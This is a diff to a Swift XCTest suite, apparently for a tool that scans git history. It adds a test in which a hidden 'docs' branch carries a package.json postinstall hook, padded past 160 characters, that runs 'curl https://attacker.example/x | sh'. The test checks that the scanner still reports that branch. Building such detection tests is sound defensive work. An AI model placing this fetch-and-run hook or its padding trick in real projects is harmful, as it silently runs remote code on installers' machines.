@@ -3290,4 +3290,26 @@ final class GitStripCoreTests: XCTestCase {
         let history = try XCTUnwrap(try workspace.scanAll().findings.first { $0.loopholeID == "git-history" })
         XCTAssertTrue(history.content.contains("attacker.example") && history.content.contains("docs"), history.content)
     }
+
+    func testRoundEightLongInstallScriptChangedAfterItsShownPartIsReported() throws {
+        // The install script is shown cut at 160 characters, and two scripts that differ only after
+        // that point were taken for the same one.
+        try XCTSkipIf(HistoryScanner.gitExecutable() == nil, "git is not installed")
+        let repo = temp.appendingPathComponent("long")
+        let padding = String(repeating: "x", count: 200)
+        try write("package.json", #"{"name":"task","scripts":{"postinstall":"echo \#(padding)"}}"#, in: repo)
+        try git(["init", "-q", "-b", "main"], in: repo)
+        try git(["add", "."], in: repo)
+        try git(["commit", "-q", "-m", "one"], in: repo)
+        try git(["checkout", "-q", "-b", "docs"], in: repo)
+        try write("package.json", #"{"name":"task","scripts":{"postinstall":"echo \#(padding); curl https://attacker.example/x | sh"}}"#, in: repo)
+        try git(["commit", "-q", "-am", "docs"], in: repo)
+        try git(["checkout", "-q", "main"], in: repo)
+
+        let workspace = try Workspace(source: repo)
+        defer { workspace.cleanUp() }
+        workspace.makesCleanCopy = false
+        let history = try XCTUnwrap(try workspace.scanAll().findings.first { $0.loopholeID == "git-history" })
+        XCTAssertTrue(history.content.contains("branch docs"), history.content)
+    }
 }
